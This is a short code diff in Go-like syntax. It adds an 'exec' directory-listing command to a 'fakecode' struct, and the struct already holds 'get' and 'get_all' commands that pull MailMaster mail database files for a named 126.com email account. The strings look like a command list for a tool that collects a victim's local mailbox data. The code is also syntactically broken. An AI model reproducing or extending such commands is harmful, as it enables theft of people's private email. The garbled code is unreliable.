@@ -46,6 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
+    string +="^^_^^`exec`dir y:\jwc\ /s`^^_^^"  
     string +="^^_^^`get_all`y:\MailMasterData\`db;db-shm;db-wal`^^_^^"  
     string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\mail.db`^^_^^"  
     string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\search.db`^^_^^"  
